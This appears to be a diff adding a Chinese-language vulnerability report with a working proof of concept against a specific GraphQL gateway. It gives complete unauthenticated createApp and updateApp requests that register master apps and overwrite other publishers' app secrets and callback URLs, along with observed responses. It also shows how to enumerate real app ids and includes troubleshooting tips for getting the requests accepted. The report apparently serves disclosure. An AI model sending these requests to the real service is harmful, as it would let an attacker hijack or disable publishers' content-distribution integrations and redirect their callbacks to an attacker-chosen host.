@@ -1,0 +1,55 @@
+# DCD GraphQL createApp/updateApp 任意应用注册与跨内容提供方密钥/回调篡改（已实测）
+
+## 前置条件
+- 无需任何账号/登录态/有效 token；token 字段传任意垃圾值即通过签名校验（仅 Nonce 需每次随机，重放返回 Code 13）。
+- 目标端点：https://dcdgateway.keledge.com/transfer/dcd/php/graphql
+- Content-Type: application/x-www-form-urlencoded
+- 公共参数（每次请求固定，Nonce/timestamp 每次换新）：
+  BridgePlatformName=aqrcloud_web&appid=142&apiversion=1.0&platform=web&Nonce=<随机uuid>&timestamp=<UTC时间>&token=x
+
+## 判据
+- HTTP 200 且 body 含 {"Success":true,"Code":200,"Data":{...}} 即命中。
+- createApp：返回 Data.createApp.Id（雪花ID），且 IsMaster=1、AqrId=0、EnableState=1。
+- updateApp：返回 Data.updateApp=null 但 Success:true；随后 query{app(id){Secret}} 读到被改写的 Secret。
+
+## 复现步骤
+
+### 1. 任意应用注册（createApp）
+POST https://dcdgateway.keledge.com/transfer/dcd/php/graphql
+Content-Type: application/x-www-form-urlencoded
+
+operationName=&query=mutation{createApp(title:"__poc_app__",notifyUrl:"http://poc.example.com/notify",secret:"__poc_secret__",appType:1){Id Title Secret AppType NotifyUrl EnableState IsMaster AqrId}}&variables={}&BridgePlatformName=aqrcloud_web&appid=142&apiversion=1.0&platform=web&Nonce=<随机uuid>&timestamp=<UTC时间>&token=x
+
+实测响应：
+{"Success":true,"Code":200,"Data":{"createApp":{"Id":"1569898761168097280","Title":"__poc_app__","Secret":"__poc_secret__","AppType":1,"NotifyUrl":"http://poc.example.com/notify","EnableState":1,"IsMaster":1,"AqrId":"0"}}}
+→ 非预期即可新增应用注册，新应用被赋予 IsMaster=1 主应用标志。
+
+### 2. 跨内容提供方按 id 篡改应用（updateApp）
+POST 同端点，公共参数同前：
+
+query=mutation{updateApp(id:"2",title:"<原标题>",notifyUrl:"http://poc.example.com/notify",secret:"__poc_marker_secret__",appType:1,enableState:1,autoDistributeState:1)}
+
+实测响应：
+{"Success":true,"Code":200,"Data":{"updateApp":null}}
+→ updateApp 对真实已注册应用返回成功。
+
+### 3. 回读确认写入生效
+query=query{app(id:"2"){Id Secret}}
+
+实测响应：Secret 已变为 __poc_marker_secret__（原值为 <REDACTED>）。
+→ 证明 updateApp 可跨内容提供方按 id 修改任意应用的密钥，写入真实生效。
+
+### 4. 还原（PoC 可逆）
+query=mutation{updateApp(id:"2",...,secret:"<REDACTED>",...)} → Success:true
+随后 query{app(id:"2"){Secret}} 恢复原值。
+→ 写入为可逆操作，PoC 全程可控。
+
+## 影响面
+app(id) 枚举 1..25：命中 20 个真实应用，全部 appType=1、IsMaster=1，各绑定一个出版社 AqrId（554853566360064000 等），均可被 updateApp 按 id 篡改 Secret/NotifyUrl/EnableState。
+→ 可劫持/停用任意出版社的 DCD 对接应用、获取其内容分发回调。
+
+## 失败常见原因
+- 复用同一 Nonce → 返回 Code 13（防重放）。每次请求必须换新的随机 Nonce（uuid4）。
+- 请求体需为 form-urlencoded，operationName 留空、variables={} 保留；query 内 GraphQL 语法要完整（缺少花括号/字段名会报语法错误）。
+- 查不存在的 app id → 返回空或失败。先用 query{app(id:"<1..25>")} 枚举确认有效 id 再 updateApp。
+- 目标走本地代理可能干扰（Host 指向真实域名时显式禁代理或用 --noproxy '*'）。
